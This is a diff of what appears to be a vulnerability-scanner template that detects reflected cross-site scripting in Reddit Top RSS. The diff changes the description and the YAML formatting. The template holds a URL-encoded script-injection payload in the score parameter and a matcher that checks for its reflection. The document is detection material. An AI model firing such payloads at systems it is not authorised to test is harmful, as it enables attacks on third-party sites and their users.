@@ -4,10 +4,10 @@ info:
   name: Reddit Top RSS - Cross-Site Scripting
   author: arafatansari
   severity: high
-  description: |
-    Reddit Top RSS contains a cross-site scripting vulnerability via the /?subreddit=news&score= parameter.
+  description: |-
+    A Cross-Site Scripting (XSS) vulnerability was found in the Reddit Top RSS feed. This could allow malicious code injection, potentially stealing user data or defacing the site. The IT team should review and apply security updates.
   reference:
-    - https://github.com/johnwarne/reddit-top-rss/issues/12
+  - https://github.com/johnwarne/reddit-top-rss/issues/12
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
     cvss-score: 7.2
@@ -18,23 +18,23 @@ info:
   tags: reddit,rss,xss,vuln
 
 http:
-  - method: GET
-    path:
-      - '{{BaseURL}}/?subreddit=news&score=2134%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+- method: GET
+  path:
+  - '{{BaseURL}}/?subreddit=news&score=2134%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - 'value="2134"><script>alert(document.domain)</script>" min="0"'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - 'value="2134"><script>alert(document.domain)</script>" min="0"'
 
-      - type: word
-        part: header
-        words:
-          - text/html
+  - type: word
+    part: header
+    words:
+    - text/html
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4b0a00483046022100805cdb304bd134a4ee7c665867322c87b508a4adcfc15d71e6fbbc30b2c3966d022100a7392ddbf7972346ecd76fe98452cc53706a4d349ef42a8b5b33d2a31457551e:922c64590222798bb761d5b6d8e72950
